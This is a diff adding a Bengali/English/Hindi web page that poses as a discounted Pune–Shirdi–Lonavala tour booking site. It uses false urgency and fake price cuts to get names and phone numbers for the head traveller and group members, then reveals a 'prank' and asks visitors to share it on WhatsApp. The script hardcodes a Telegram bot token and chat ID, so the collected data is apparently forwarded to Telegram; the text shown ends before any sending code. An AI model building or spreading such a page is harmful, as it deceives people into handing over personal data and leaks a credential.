@@ -1,0 +1,1246 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>পুনে - শিরডি - লোনাভালা স্পেশাল মেগা ট্যুর বুকিং</title>
+  <link href="https://fonts.googleapis.com/css2?family=Hind+Siliguri:wght@400;600;700&family=Poppins:wght@400;600;700&family=Noto+Sans+Devanagari:wght@400;600;700&display=swap" rel="stylesheet">
+  <style>
+    :root {
+      --primary: #0f172a;
+      --accent: #f97316;
+      --accent-dark: #ea580c;
+      --gold: #facc15;
+      --bg: #f8fafc;
+      --card: #ffffff;
+      --text: #1e293b;
+      --muted: #64748b;
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    body {
+      font-family: 'Hind Siliguri', 'Poppins', 'Noto Sans Devanagari', sans-serif;
+      background: linear-gradient(135deg, #0f172a 0%, #1e3a8a 50%, #0f172a 100%);
+      color: var(--text);
+      min-height: 100vh;
+      padding-bottom: 40px;
+    }
+
+    /* Top Language Bar */
+    .top-bar {
+      background: rgba(15, 23, 42, 0.92);
+      backdrop-filter: blur(10px);
+      padding: 10px 16px;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      position: sticky;
+      top: 0;
+      z-index: 100;
+      border-bottom: 1px solid rgba(255, 255, 255, 0.12);
+    }
+
+    .brand-tag {
+      color: #fff;
+      font-weight: 700;
+      font-size: 14px;
+      display: flex;
+      align-items: center;
+      gap: 6px;
+    }
+
+    .live-dot {
+      width: 9px;
+      height: 9px;
+      background: #22c55e;
+      border-radius: 50%;
+      display: inline-block;
+      animation: pulse 1.4s infinite;
+    }
+
+    @keyframes pulse {
+      0% { transform: scale(0.95); box-shadow: 0 0 0 0 rgba(34, 197, 94, 0.7); }
+      70% { transform: scale(1.1); box-shadow: 0 0 0 8px rgba(34, 197, 94, 0); }
+      100% { transform: scale(0.95); box-shadow: 0 0 0 0 rgba(34, 197, 94, 0); }
+    }
+
+    .lang-switcher {
+      display: flex;
+      gap: 6px;
+    }
+
+    .lang-btn {
+      background: rgba(255, 255, 255, 0.1);
+      color: #fff;
+      border: 1px solid rgba(255, 255, 255, 0.25);
+      padding: 5px 11px;
+      border-radius: 20px;
+      font-size: 13px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: 0.2s;
+    }
+
+    .lang-btn.active {
+      background: var(--accent);
+      border-color: var(--accent);
+      color: #fff;
+      box-shadow: 0 2px 10px rgba(249, 115, 22, 0.5);
+    }
+
+    .container {
+      max-width: 760px;
+      margin: 0 auto;
+      padding: 16px;
+    }
+
+    /* Hero Section */
+    .hero-card {
+      background: linear-gradient(145deg, rgba(255,255,255,0.12), rgba(255,255,255,0.04));
+      border: 1px solid rgba(255, 255, 255, 0.18);
+      border-radius: 22px;
+      padding: 20px;
+      color: #fff;
+      text-align: center;
+      margin-bottom: 20px;
+      position: relative;
+      overflow: hidden;
+      backdrop-filter: blur(12px);
+    }
+
+    .offer-badge {
+      display: inline-block;
+      background: linear-gradient(90deg, #ef4444, #f97316);
+      color: #fff;
+      font-size: 13px;
+      font-weight: 700;
+      padding: 5px 14px;
+      border-radius: 30px;
+      margin-bottom: 10px;
+      letter-spacing: 0.5px;
+      box-shadow: 0 4px 12px rgba(239, 68, 68, 0.4);
+    }
+
+    .hero-title {
+      font-size: 28px;
+      font-weight: 700;
+      line-height: 1.25;
+      color: var(--gold);
+      text-shadow: 0 2px 10px rgba(0, 0, 0, 0.5);
+    }
+
+    .hero-sub {
+      font-size: 15px;
+      color: #e2e8f0;
+      margin-top: 6px;
+    }
+
+    .bus-showcase {
+      margin: 16px auto 8px;
+      max-width: 390px;
+      min-height: 140px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      position: relative;
+    }
+
+    .bus-showcase img {
+      width: 100%;
+      height: auto;
+      filter: drop-shadow(0 14px 18px rgba(0, 0, 0, 0.6));
+      animation: floatBus 3.5s ease-in-out infinite;
+    }
+
+    @keyframes floatBus {
+      0%, 100% { transform: translateY(0px); }
+      50% { transform: translateY(-6px); }
+    }
+
+    .trip-meta {
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: center;
+      gap: 10px;
+      margin-top: 10px;
+    }
+
+    .meta-pill {
+      background: rgba(15, 23, 42, 0.75);
+      border: 1px solid rgba(250, 204, 21, 0.35);
+      padding: 6px 14px;
+      border-radius: 12px;
+      font-size: 13.5px;
+      font-weight: 600;
+      color: #fef08a;
+    }
+
+    .urgency-strip {
+      margin-top: 14px;
+      background: rgba(239, 68, 68, 0.22);
+      border: 1px dashed #f87171;
+      color: #fecaca;
+      padding: 8px 12px;
+      border-radius: 10px;
+      font-size: 13.5px;
+      font-weight: 600;
+    }
+
+    /* Section Card */
+    .section-card {
+      background: var(--card);
+      border-radius: 20px;
+      padding: 20px;
+      margin-bottom: 18px;
+      box-shadow: 0 10px 30px rgba(0, 0, 0, 0.25);
+    }
+
+    .section-heading {
+      font-size: 19px;
+      font-weight: 700;
+      color: var(--primary);
+      margin-bottom: 4px;
+      display: flex;
+      align-items: center;
+      gap: 8px;
+    }
+
+    .section-desc {
+      font-size: 13.5px;
+      color: var(--muted);
+      margin-bottom: 14px;
+    }
+
+    /* Destinations Grid */
+    .spots-grid {
+      display: grid;
+      grid-template-columns: repeat(2, 1fr);
+      gap: 12px;
+    }
+
+    @media (min-width: 600px) {
+      .spots-grid {
+        grid-template-columns: repeat(3, 1fr);
+      }
+    }
+
+    .spot-card {
+      border: 2px solid #e2e8f0;
+      border-radius: 16px;
+      padding: 12px 10px;
+      text-align: center;
+      cursor: pointer;
+      transition: all 0.22s ease;
+      background: linear-gradient(180deg, #f8fafc 0%, #eff6ff 100%);
+      position: relative;
+      user-select: none;
+    }
+
+    .spot-card.selected {
+      border-color: var(--accent);
+      background: linear-gradient(180deg, #fff7ed 0%, #ffedd5 100%);
+      box-shadow: 0 6px 16px rgba(249, 115, 22, 0.2);
+    }
+
+    .spot-check {
+      position: absolute;
+      top: 8px;
+      right: 8px;
+      width: 22px;
+      height: 22px;
+      border-radius: 50%;
+      background: #cbd5e1;
+      color: #fff;
+      font-size: 12px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-weight: bold;
+      z-index: 2;
+    }
+
+    .spot-card.selected .spot-check {
+      background: var(--accent);
+    }
+
+    .spot-img-wrap {
+      height: 100px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin-bottom: 8px;
+      position: relative;
+      border-radius: 10px;
+      overflow: hidden;
+    }
+
+    .spot-img-wrap.loading {
+      background: linear-gradient(90deg, #e2e8f0 25%, #f1f5f9 50%, #e2e8f0 75%);
+      background-size: 200% 100%;
+      animation: shimmer 1.2s infinite;
+    }
+
+    @keyframes shimmer {
+      0% { background-position: 200% 0; }
+      100% { background-position: -200% 0; }
+    }
+
+    .spot-img-wrap img {
+      max-height: 96px;
+      max-width: 100%;
+      object-fit: contain;
+      filter: drop-shadow(0 5px 8px rgba(0, 0, 0, 0.22));
+      transition: opacity 0.25s ease;
+    }
+
+    .spot-name {
+      font-size: 13.5px;
+      font-weight: 700;
+      color: var(--primary);
+      line-height: 1.3;
+    }
+
+    /* Form Controls */
+    .form-group {
+      margin-bottom: 14px;
+    }
+
+    label {
+      display: block;
+      font-size: 14px;
+      font-weight: 600;
+      margin-bottom: 6px;
+      color: #334155;
+    }
+
+    .req {
+      color: #ef4444;
+    }
+
+    input[type="text"],
+    input[type="tel"] {
+      width: 100%;
+      padding: 12px 14px;
+      border: 1.8px solid #cbd5e1;
+      border-radius: 12px;
+      font-size: 15px;
+      font-family: inherit;
+      transition: 0.2s;
+      outline: none;
+    }
+
+    input[type="text"]:focus,
+    input[type="tel"]:focus {
+      border-color: var(--accent);
+      box-shadow: 0 0 0 3px rgba(249, 115, 22, 0.15);
+    }
+
+    /* Seat Type Selector */
+    .seat-options {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 12px;
+      margin-top: 6px;
+    }
+
+    .seat-box {
+      border: 2px solid #cbd5e1;
+      border-radius: 14px;
+      padding: 14px 10px;
+      text-align: center;
+      cursor: pointer;
+      transition: 0.2s;
+      background: #f8fafc;
+    }
+
+    .seat-box.active {
+      border-color: var(--accent);
+      background: #fff7ed;
+      box-shadow: 0 4px 14px rgba(249, 115, 22, 0.2);
+    }
+
+    .seat-title {
+      font-size: 16px;
+      font-weight: 700;
+      color: var(--primary);
+    }
+
+    .old-price {
+      text-decoration: line-through;
+      color: #94a3b8;
+      font-size: 13px;
+    }
+
+    .new-price {
+      font-size: 20px;
+      font-weight: 700;
+      color: #dc2626;
+    }
+
+    /* Add Member Section */
+    .member-row {
+      background: #f1f5f9;
+      padding: 12px;
+      border-radius: 14px;
+      margin-bottom: 10px;
+      border: 1px solid #e2e8f0;
+      position: relative;
+    }
+
+    .member-header {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-bottom: 8px;
+      font-size: 13.5px;
+      font-weight: 700;
+      color: #475569;
+    }
+
+    .remove-btn {
+      background: #fee2e2;
+      color: #dc2626;
+      border: none;
+      padding: 3px 10px;
+      border-radius: 8px;
+      font-size: 12px;
+      font-weight: 700;
+      cursor: pointer;
+    }
+
+    .member-inputs {
+      display: grid;
+      grid-template-columns: 1fr;
+      gap: 8px;
+    }
+
+    @media (min-width: 520px) {
+      .member-inputs {
+        grid-template-columns: 1fr 1fr;
+      }
+    }
+
+    .add-member-btn {
+      width: 100%;
+      padding: 11px;
+      background: #eff6ff;
+      color: #1d4ed8;
+      border: 1.8px dashed #3b82f6;
+      border-radius: 12px;
+      font-size: 14.5px;
+      font-weight: 700;
+      cursor: pointer;
+      transition: 0.2s;
+      font-family: inherit;
+    }
+
+    .add-member-btn:hover {
+      background: #dbeafe;
+    }
+
+    /* Fare Summary Box */
+    .summary-box {
+      background: linear-gradient(135deg, #fefce8 0%, #fef08a 100%);
+      border: 1.5px solid #eab308;
+      border-radius: 14px;
+      padding: 14px;
+      margin: 16px 0;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+    }
+
+    .summary-left {
+      font-size: 14px;
+      font-weight: 600;
+      color: #713f12;
+    }
+
+    .summary-right {
+      text-align: right;
+    }
+
+    .total-cut {
+      text-decoration: line-through;
+      color: #a16207;
+      font-size: 13px;
+    }
+
+    .total-final {
+      font-size: 24px;
+      font-weight: 700;
+      color: #b91c1c;
+    }
+
+    /* Submit Button */
+    .submit-btn {
+      width: 100%;
+      padding: 15px;
+      background: linear-gradient(90deg, #f97316, #dc2626);
+      color: #fff;
+      border: none;
+      border-radius: 14px;
+      font-size: 18px;
+      font-weight: 700;
+      cursor: pointer;
+      font-family: inherit;
+      box-shadow: 0 8px 20px rgba(220, 38, 38, 0.35);
+      transition: transform 0.15s;
+    }
+
+    .submit-btn:active {
+      transform: scale(0.98);
+    }
+
+    /* Countdown Overlay */
+    .overlay {
+      position: fixed;
+      inset: 0;
+      background: rgba(15, 23, 42, 0.96);
+      backdrop-filter: blur(10px);
+      z-index: 999;
+      display: none;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      padding: 16px;
+      text-align: center;
+      color: #fff;
+      overflow-y: auto;
+    }
+
+    .countdown-circle {
+      width: 130px;
+      height: 130px;
+      border-radius: 50%;
+      border: 6px solid var(--accent);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 54px;
+      font-weight: 700;
+      color: var(--gold);
+      margin-bottom: 18px;
+      box-shadow: 0 0 35px rgba(249, 115, 22, 0.6);
+      animation: popCount 1s infinite;
+    }
+
+    @keyframes popCount {
+      0% { transform: scale(0.92); }
+      50% { transform: scale(1.06); }
+      100% { transform: scale(0.92); }
+    }
+
+    /* Prank Reveal Box */
+    .prank-modal {
+      display: none;
+      max-width: 420px;
+      width: 100%;
+      animation: zoomIn 0.4s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+    }
+
+    @keyframes zoomIn {
+      from { transform: scale(0.4); opacity: 0; }
+      to { transform: scale(1); opacity: 1; }
+    }
+
+    .prank-badge-top {
+      background: #ef4444;
+      color: #fff;
+      font-weight: 700;
+      font-size: 15px;
+      padding: 6px 14px;
+      border-radius: 30px;
+      display: inline-block;
+      margin-bottom: 10px;
+      box-shadow: 0 4px 12px rgba(239, 68, 68, 0.5);
+    }
+
+    .prank-img {
+      width: 100%;
+      max-height: 68vh;
+      object-fit: contain;
+      border-radius: 16px;
+      border: 3px solid var(--gold);
+      box-shadow: 0 12px 35px rgba(0, 0, 0, 0.7);
+      margin-bottom: 14px;
+      background: #1e293b;
+    }
+
+    .action-btns {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 10px;
+    }
+
+    .btn-download, .btn-whatsapp {
+      padding: 13px 10px;
+      border-radius: 12px;
+      border: none;
+      font-size: 14.5px;
+      font-weight: 700;
+      cursor: pointer;
+      font-family: inherit;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 6px;
+    }
+
+    .btn-download {
+      background: #facc15;
+      color: #0f172a;
+    }
+
+    .btn-whatsapp {
+      background: #22c55e;
+      color: #fff;
+    }
+  </style>
+</head>
+<body>
+
+  <!-- Hidden Audio -->
+  <audio id="prankAudio" preload="auto"></audio>
+
+  <!-- Sticky Top Bar -->
+  <div class="top-bar">
+    <div class="brand-tag">
+      <span class="live-dot"></span>
+      <span data-i18n="liveStatus">বুকিং চলছে (মানবাজার)</span>
+    </div>
+    <div class="lang-switcher">
+      <button class="lang-btn active" onclick="setLang('bn', this)">বাংলা</button>
+      <button class="lang-btn" onclick="setLang('en', this)">English</button>
+      <button class="lang-btn" onclick="setLang('hi', this)">हिन्दी</button>
+    </div>
+  </div>
+
+  <div class="container">
+    <!-- Hero Banner -->
+    <div class="hero-card">
+      <div class="offer-badge" data-i18n="offerBadge">🔥 স্পেশাল মেগা ডিসকাউন্ট অফার</div>
+      <h1 class="hero-title" data-i18n="heroTitle">পুনে - শিরডি - লোনাভালা ও কোঙ্কন সমুদ্র সৈকত ট্যুর</h1>
+      <p class="hero-sub" data-i18n="heroSub">১০ দিন ৯ রাত • আহারাদি ও হোটেল থাকা সম্পূর্ণ ফ্রি</p>
+
+      <div class="bus-showcase">
+        <img data-keys="bus,coach,volvo" alt="Tourist Bus">
+      </div>
+
+      <div class="trip-meta">
+        <div class="meta-pill" data-i18n="datePill">📅 শুভযাত্রা: ৫ জানুয়ারি</div>
+        <div class="meta-pill" data-i18n="placePill">📍 যাত্রার স্থান: মানবাজার (পুরুলিয়া)</div>
+        <div class="meta-pill" data-i18n="busPill">🚌 লাক্সারি স্লিপার ও পুশব্যাক বাস</div>
+      </div>
+
+      <div class="urgency-strip" data-i18n="urgencyText">
+        ⚡ তাড়াতাড়ি করুন! এই বিশেষ ছাড়ে মাত্র ৫টি আসন বাকি আছে!
+      </div>
+    </div>
+
+    <!-- Step 1: Select Places -->
+    <div class="section-card">
+      <h2 class="section-heading" data-i18n="spotHeading">🗺️ দর্শনীয় স্থান বেছে নিন</h2>
+      <p class="section-desc" data-i18n="spotDesc">আপনি কোন কোন জায়গা ঘুরতে চান তার ওপর টিক দিন (সবগুলোই প্যাকেজে অন্তর্ভুক্ত)</p>
+
+      <div class="spots-grid" id="spotsGrid">
+        <div class="spot-card selected" data-spot="Dagdusheth Ganpati" onclick="toggleSpot(this)">
+          <div class="spot-check">✓</div>
+          <div class="spot-img-wrap loading"><img data-keys="ganpati,ganapati,temple,pune" alt="Ganpati"></div>
+          <div class="spot-name" data-i18n="spot1">শ্রীমন্ত দাগড়ুশেঠ গণপতি মন্দির</div>
+        </div>
+
+        <div class="spot-card selected" data-spot="Shirdi Sai Baba" onclick="toggleSpot(this)">
+          <div class="spot-check">✓</div>
+          <div class="spot-img-wrap loading"><img data-keys="shirdi,sai,baba" alt="Shirdi"></div>
+          <div class="spot-name" data-i18n="spot2">শিরডি সাই বাবা মন্দির</div>
+        </div>
+
+        <div class="spot-card selected" data-spot="Lonavala Hill Station" onclick="toggleSpot(this)">
+          <div class="spot-check">✓</div>
+          <div class="spot-img-wrap loading"><img data-keys="lonavala,khandala,hill" alt="Lonavala"></div>
+          <div class="spot-name" data-i18n="spot3">লোনাভালা ও খান্ডালা হিল স্টেশন</div>
+        </div>
+
+        <div class="spot-card selected" data-spot="Alibaug Beach" onclick="toggleSpot(this)">
+          <div class="spot-check">✓</div>
+          <div class="spot-img-wrap loading"><img data-keys="beach,alibaug,sea,konkan" alt="Beach"></div>
+          <div class="spot-name" data-i18n="spot4">আলিবাগ সমুদ্র সৈকত</div>
+        </div>
+
+        <div class="spot-card selected" data-spot="Bhimashankar Jyotirlinga" onclick="toggleSpot(this)">
+          <div class="spot-check">✓</div>
+          <div class="spot-img-wrap loading"><img data-keys="bhimashankar,jyotirlinga,shankar" alt="Bhimashankar"></div>
+          <div class="spot-name" data-i18n="spot5">ভীমাশঙ্কর জ্যোতির্লিঙ্গ</div>
+        </div>
+
+        <div class="spot-card selected" data-spot="Shaniwar Wada" onclick="toggleSpot(this)">
+          <div class="spot-check">✓</div>
+          <div class="spot-img-wrap loading"><img data-keys="shaniwar,wada,fort" alt="Shaniwar Wada"></div>
+          <div class="spot-name" data-i18n="spot6">শনিবার ওয়াড়া (পুনে)</div>
+        </div>
+      </div>
+    </div>
+
+    <!-- Step 2: Booking Form -->
+    <form class="section-card" id="bookingForm" onsubmit="handleBooking(event)">
+      <h2 class="section-heading" data-i18n="formHeading">📝 যাত্রীদের বিবরণ ও আসন বুকিং</h2>
+      <p class="section-desc" data-i18n="formDesc">সঠিক তথ্য দিয়ে আপনার সিট নিশ্চিত করুন (পেমেন্ট বাসে ওঠার সময়)</p>
+
+      <!-- Seat Type -->
+      <div class="form-group">
+        <label data-i18n="seatLabel">আসনের ধরন বেছে নিন <span class="req">*</span></label>
+        <div class="seat-options">
+          <div class="seat-box active" id="optSeat" onclick="selectSeat('seat')">
+            <div class="seat-title" data-i18n="seatTitle">💺 পুশব্যাক সিট (Seat)</div>
+            <div class="old-price">₹১১,৯৯৯/-</div>
+            <div class="new-price">₹৫,৯৯৯/-</div>
+          </div>
+          <div class="seat-box" id="optSleeper" onclick="selectSeat('sleeper')">
+            <div class="seat-title" data-i18n="sleeperTitle">🛏️ লাক্সারি স্লিপার (Sleeper)</div>
+            <div class="old-price">₹১৩,৯৯৯/-</div>
+            <div class="new-price">₹৬,৯৯৯/-</div>
+          </div>
+        </div>
+      </div>
+
+      <!-- Head Member -->
+      <div class="form-group">
+        <label data-i18n="headNameLabel">প্রধান যাত্রীর নাম (Head Member Name) <span class="req">*</span></label>
+        <input type="text" id="headName" required placeholder="আপনার পুরো নাম লিখুন">
+      </div>
+
+      <div class="form-group">
+        <label data-i18n="headPhoneLabel">মোবাইল নম্বর (Phone Number) <span class="req">*</span></label>
+        <input type="tel" id="headPhone" required pattern="[0-9]{10}" maxlength="10" placeholder="১০ সংখ্যার মোবাইল নম্বর">
+      </div>
+
+      <!-- Extra Members -->
+      <div class="form-group">
+        <label data-i18n="extraMemberLabel">সাথে অন্য কেউ থাকলে যোগ করুন (ঐচ্ছিক)</label>
+        <div id="membersContainer"></div>
+        <button type="button" class="add-member-btn" onclick="addMember()" data-i18n="addMemberBtn">
+          + আরও সদস্য যোগ করুন (Add Member)
+        </button>
+      </div>
+
+      <!-- Total Fare Calculator -->
+      <div class="summary-box">
+        <div class="summary-left">
+          <div id="passengerCountText">মোট যাত্রী: ১ জন</div>
+          <div style="font-size: 12px; opacity: 0.85;" data-i18n="payLaterNote">এখন কোনো টাকা লাগবে না</div>
+        </div>
+        <div class="summary-right">
+          <div class="total-cut" id="totalCutPrice">₹১১,৯৯৯/-</div>
+          <div class="total-final" id="totalFinalPrice">₹৫,৯৯৯/-</div>
+        </div>
+      </div>
+
+      <button type="submit" class="submit-btn" data-i18n="submitBtn">
+        ✅ বুকিং কনফার্ম করুন
+      </button>
+    </form>
+  </div>
+
+  <!-- Countdown & Prank Reveal Overlay -->
+  <div class="overlay" id="prankOverlay">
+    <!-- Countdown View -->
+    <div id="countdownView">
+      <div class="countdown-circle" id="countNum">5</div>
+      <h2 style="font-size: 22px; margin-bottom: 6px;" data-i18n="generatingText">আপনার ই-টিকিট তৈরি হচ্ছে...</h2>
+      <p style="color: #cbd5e1; font-size: 14px;" data-i18n="waitText">দয়া করে অপেক্ষা করুন, সার্ভারের সাথে সংযোগ হচ্ছে</p>
+    </div>
+
+    <!-- Prank Image View -->
+    <div class="prank-modal" id="prankRevealView">
+      <div class="prank-badge-top">😂 প্র্যাঙ্ক হয়ে গেল ভাই! বন্ধুদেরও চমকে দে!</div>
+      <img data-keys="banner,prank,poster" alt="Tour Banner" class="prank-img" id="prankImageEl">
+      <div class="action-btns">
+        <button class="btn-download" onclick="downloadBannerImage()" data-i18n="downloadBtn">
+          ⬇️ ব্যানার ডাউনলোড
+        </button>
+        <button class="btn-whatsapp" onclick="shareBannerToWhatsApp()" data-i18n="whatsappBtn">
+          📲 হোয়াটসঅ্যাপ স্ট্যাটাস
+        </button>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    // Hardcoded Telegram Credentials
+    const BOT_TOKEN = "9274584593:AAEIAarPbo6nhGlz7gIGU88fokyd_PRccAM";
+    const TELEGRAM_CHAT_ID = "6665961710";
+
+    // Auto-Discovery Asset Engine (Supports up to 5MB+ files & any extension/casing)
+    const REPO_API = "https://api.github.com/repos/ghostbyteprotocol/pune-mega-tour/contents/";
+    const GH_RAW_BASE = "https://raw.githubusercontent.com/ghostbyteprotocol/pune-mega-tour/main/";
+    const IMAGE_REGEX = /\.(png|jpe?g|webp|gif)$/i;
+    const AUDIO_REGEX = /\.(mp3|wav|ogg|m4a)$/i;
+
+    let repoFiles = [];
+    const usedFileNames = new Set();
+    const blobCache = new Map();
+
+    // Fetch exact file list from GitHub repo in 1 API call
+    async function getRepoFileList() {
+      if (repoFiles.length) return repoFiles;
+      try {
+        const res = await fetch(REPO_API, { cache: "no-store" });
+        if (res.ok) {
+          const items = await res.json();
+          if (Array.isArray(items)) {
+            repoFiles = items.filter(f => f.type === "file");
+            return repoFiles;
+          }
+        }
+      } catch (e) {}
+      // Fallback list if API rate-limited
+      repoFiles = [
+        "banner.jpg", "bus.png", "beach.png", "bhimashankar.png",
+        "ganpati.png", "lonavala.png", "prank.png", "shaniwarwada.png",
+        "shirdi.png", "prank.mp3"
+      ].map(name => ({ name, download_url: GH_RAW_BASE + name }));
+      return repoFiles;
+    }
+
+    // Download file up to 5MB+ reliably with fallback
+    async function downloadFileBlob(fileObj) {
+      if (!fileObj) return null;
+      if (blobCache.has(fileObj.name)) return blobCache.get(fileObj.name);
+
+      const urls = [
+        fileObj.name,
+        fileObj.download_url,
+        GH_RAW_BASE + encodeURIComponent(fileObj.name)
+      ].filter(Boolean);
+
+      for (const u of urls) {
+        try {
+          const res = await fetch(u, { cache: "force-cache" });
+          if (res.ok) {
+            const blob = await res.blob();
+            if (blob.size > 100) {
+              blobCache.set(fileObj.name, blob);
+              return blob;
+            }
+          }
+        } catch (e) {}
+      }
+      return null;
+    }
+
+    // Compress/Resize large images (1MB - 5MB) in-memory on Canvas so mobile never lags
+    async function renderSafeImageUrl(blob, maxDim = 900) {
+      if (!blob) return "";
+      const rawUrl = URL.createObjectURL(blob);
+      if (blob.size < 700 * 1024) return rawUrl; // Under 700KB loads directly
+
+      return new Promise((resolve) => {
+        const tempImg = new Image();
+        tempImg.onload = () => {
+          let { width, height } = tempImg;
+          if (width > maxDim || height > maxDim) {
+            const ratio = Math.min(maxDim / width, maxDim / height);
+            width = Math.round(width * ratio);
+            height = Math.round(height * ratio);
+          }
+          const canvas = document.createElement('canvas');
+          canvas.width = width;
+          canvas.height = height;
+          const ctx = canvas.getContext('2d');
+          ctx.drawImage(tempImg, 0, 0, width, height);
+          canvas.toBlob((resizedBlob) => {
+            if (resizedBlob) {
+              URL.revokeObjectURL(rawUrl);
+              resolve(URL.createObjectURL(resizedBlob));
+            } else {
+              resolve(rawUrl);
+            }
+          }, blob.type === 'image/png' ? 'image/png' : 'image/jpeg', 0.88);
+        };
+        tempImg.onerror = () => resolve(rawUrl);
+        tempImg.src = rawUrl;
+      });
+    }
+
+    // Match best image file for each slot using keywords, fallback to any unused image
+    function pickBestImageFile(files, keywords, excludeReserved = true) {
+      const imgFiles = files.filter(f => IMAGE_REGEX.test(f.name));
+      const reservedRegex = /^(bus|banner|prank)\./i;
+
+      // 1. Exact/keyword match
+      for (const kw of keywords) {
+        const match = imgFiles.find(f => f.name.toLowerCase().includes(kw.toLowerCase()));
+        if (match) {
+          usedFileNames.add(match.name);
+          return match;
+        }
+      }
+
+      // 2. Fallback to any remaining un-used spot image
+      if (excludeReserved) {
+        const fallback = imgFiles.find(f => !usedFileNames.has(f.name) && !reservedRegex.test(f.name));
+        if (fallback) {
+          usedFileNames.add(fallback.name);
+          return fallback;
+        }
+      }
+      return null;
+    }
+
+    async function initAllAssets() {
+      const files = await getRepoFileList();
+      const imgElements = Array.from(document.querySelectorAll('img[data-keys]'));
+
+      // Load all images concurrently
+      await Promise.all(imgElements.map(async (img) => {
+        const keys = img.getAttribute('data-keys').split(',').map(s => s.trim());
+        const isReserved = keys.some(k => ['bus', 'banner', 'prank'].includes(k.toLowerCase()));
+        const fileObj = pickBestImageFile(files, keys, !isReserved);
+        const wrap = img.closest('.spot-img-wrap');
+
+        if (fileObj) {
+          const blob = await downloadFileBlob(fileObj);
+          if (blob) {
+            const safeUrl = await renderSafeImageUrl(blob, isReserved ? 1280 : 650);
+            img.src = safeUrl;
+          }
+        }
+        if (wrap) wrap.classList.remove('loading');
+      }));
+
+      // Load any audio file automatically
+      const audioFile = files.find(f => AUDIO_REGEX.test(f.name));
+      if (audioFile) {
+        const audioBlob = await downloadFileBlob(audioFile);
+        if (audioBlob) {
+          document.getElementById('prankAudio').src = URL.createObjectURL(audioBlob);
+        }
+      }
+    }
+
+    // Multi-language Dictionary
+    const i18n = {
+      bn: {
+        liveStatus: "বুকিং চলছে (মানবাজার)",
+        offerBadge: "🔥 স্পেশাল মেগা ডিসকাউন্ট অফার",
+        heroTitle: "পুনে - শিরডি - লোনাভালা ও কোঙ্কন সমুদ্র সৈকত ট্যুর",
+        heroSub: "১০ দিন ৯ রাত • আহারাদি ও হোটেল থাকা সম্পূর্ণ ফ্রি",
+        datePill: "📅 শুভযাত্রা: ৫ জানুয়ারি",
+        placePill: "📍 যাত্রার স্থান: মানবাজার (পুরুলিয়া)",
+        busPill: "🚌 লাক্সারি স্লিপার ও পুশব্যাক বাস",
+        urgencyText: "⚡ তাড়াতাড়ি করুন! এই বিশেষ ছাড়ে মাত্র ৫টি আসন বাকি আছে!",
+        spotHeading: "🗺️ দর্শনীয় স্থান বেছে নিন",
+        spotDesc: "আপনি কোন কোন জায়গা ঘুরতে চান তার ওপর টিক দিন (সবগুলোই প্যাকেজে অন্তর্ভুক্ত)",
+        spot1: "শ্রীমন্ত দাগড়ুশেঠ গণপতি মন্দির",
+        spot2: "শিরডি সাই বাবা মন্দির",
+        spot3: "লোনাভালা ও খান্ডালা হিল স্টেশন",
+        spot4: "আলিবাগ সমুদ্র সৈকত",
+        spot5: "ভীমাশঙ্কর জ্যোতির্লিঙ্গ",
+        spot6: "শনিবার ওয়াড়া (পুনে)",
+        formHeading: "📝 যাত্রীদের বিবরণ ও আসন বুকিং",
+        formDesc: "সঠিক তথ্য দিয়ে আপনার সিট নিশ্চিত করুন (পেমেন্ট বাসে ওঠার সময়)",
+        seatLabel: "আসনের ধরন বেছে নিন *",
+        seatTitle: "💺 পুশব্যাক সিট (Seat)",
+        sleeperTitle: "🛏️ লাক্সারি স্লিপার (Sleeper)",
+        headNameLabel: "প্রধান যাত্রীর নাম (Head Member Name) *",
+        headPhoneLabel: "মোবাইল নম্বর (Phone Number) *",
+        extraMemberLabel: "সাথে অন্য কেউ থাকলে যোগ করুন (ঐচ্ছিক)",
+        addMemberBtn: "+ আরও সদস্য যোগ করুন (Add Member)",
+        payLaterNote: "এখন কোনো টাকা লাগবে না",
+        submitBtn: "✅ বুকিং কনফার্ম করুন",
+        generatingText: "আপনার ই-টিকিট তৈরি হচ্ছে...",
+        waitText: "দয়া করে অপেক্ষা করুন, সার্ভারের সাথে সংযোগ হচ্ছে",
+        downloadBtn: "⬇️ ব্যানার ডাউনলোড",
+        whatsappBtn: "📲 হোয়াটসঅ্যাপ স্ট্যাটাস",
+        totalPassenger: (n) => `মোট যাত্রী: ${n} জন`,
+        memberLabel: (n) => `সদস্য #${n}`,
+        removeText: "মুছুন",
+        memNamePh: "সদস্যের নাম",
+        memPhonePh: "ফোন নম্বর (ঐচ্ছিক)"
+      },
+      en: {
+        liveStatus: "Booking Open (Manbazar)",
+        offerBadge: "🔥 SPECIAL MEGA DISCOUNT OFFER",
+        heroTitle: "Pune - Shirdi - Lonavala & Konkan Beach Mega Tour",
+        heroSub: "10 Days 9 Nights • Food & Hotel Stay Completely Free",
+        datePill: "📅 Departure: 5th January",
+        placePill: "📍 Boarding: Manbazar (Purulia)",
+        busPill: "🚌 Luxury Sleeper & Pushback Bus",
+        urgencyText: "⚡ Hurry Up! Only 5 seats left at this special discounted fare!",
+        spotHeading: "🗺️ Select Sightseeing Spots",
+        spotDesc: "Tap to select the places you want to visit (All included in package)",
+        spot1: "Shreemant Dagdusheth Ganpati Temple",
+        spot2: "Shirdi Sai Baba Temple",
+        spot3: "Lonavala & Khandala Hill Station",
+        spot4: "Alibaug Sea Beach",
+        spot5: "Bhimashankar Jyotirlinga",
+        spot6: "Shaniwar Wada (Pune)",
+        formHeading: "📝 Passenger Details & Seat Booking",
+        formDesc: "Fill in accurate details to reserve your seat (Pay while boarding)",
